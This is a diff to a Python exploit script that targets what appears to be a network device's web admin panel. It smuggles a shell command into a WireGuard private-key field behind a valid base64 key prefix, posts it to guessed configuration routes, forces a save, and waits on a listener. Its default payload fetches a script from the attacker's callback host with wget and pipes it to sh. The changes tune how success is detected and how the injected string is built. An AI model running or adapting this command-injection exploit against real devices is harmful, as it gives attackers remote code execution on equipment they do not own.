@@ -136,7 +136,7 @@ def do_apply(s, payload):
         {"name": "wg0", "type": "wireguard", "private_key": payload, "listen_port": "51820",
          "ipaddr": "10.99.0.2/24"},
     ]
-    accepted = False
+    accepted = []
     for path in SETS:
         for i, form in enumerate(forms):
             try:
@@ -145,8 +145,8 @@ def do_apply(s, payload):
                 print(f"  [{path} form{i}] ERR {e}")
                 continue
             print(f"  [{path} form{i}] {st} body={body[:120]!r}")
-            if st < 500:
-                accepted = True
+            if 200 <= st < 400:  # 404 = route guess missed, not an accept
+                accepted.append(f"{path} form{i}")
     return accepted
 
 
@@ -191,7 +191,8 @@ def main():
     ap.add_argument("--pass", dest="pw", required=True)
     ap.add_argument("--callback-ip", required=True)
     ap.add_argument("--listen-port", type=int, default=8000)
-    ap.add_argument("--payload", default="")
+    ap.add_argument("--payload", default="",
+                    help="shell command payload; the generated key prefix is prepended")
     ap.add_argument("--key-prefix", default="",
                     help="valid base64 32-byte key to precede the payload (default: random)")
     ap.add_argument("--list", action="store_true")
@@ -200,8 +201,8 @@ def main():
     ARGS = ap.parse_args()
     ARGS.key_prefix = make_key_prefix(ARGS.key_prefix)
     if not ARGS.payload:
-        ARGS.payload = (f"{ARGS.key_prefix};"
-                        f"wget -qO- http://{ARGS.callback_ip}:{ARGS.listen_port}/p.sh|sh;")
+        ARGS.payload = f"wget -qO- http://{ARGS.callback_ip}:{ARGS.listen_port}/p.sh|sh;"
+    ARGS.payload = f"{ARGS.key_prefix};{ARGS.payload.rstrip(';')};"
     print(f"[*] injected key: {ARGS.payload}")
     if ARGS.listen:
         listener()
@@ -212,13 +213,14 @@ def main():
     if ARGS.list or ARGS.apply:
         do_list(s)
     if ARGS.apply:
-        ok = do_apply(s, ARGS.payload)
-        if ok:
+        accepted = do_apply(s, ARGS.payload)
+        if accepted:
+            print(f"[*] candidate routes accepted: {', '.join(accepted)}")
             do_save(s)
-        print(f"[*] apply requests sent={'yes' if ok else 'no'}; watch the listener/callback")
+        print(f"[*] apply requests sent={'yes' if accepted else 'no'}; watch the listener/callback")
         print("[*] if the callback is silent, open the VPN page and press Save/Apply, "
               "or paste the printed payload by hand")
-        if not ok:
+        if not accepted:
             sys.exit(3)
     if ARGS.listen:
         print("[*] Ctrl-C to stop")
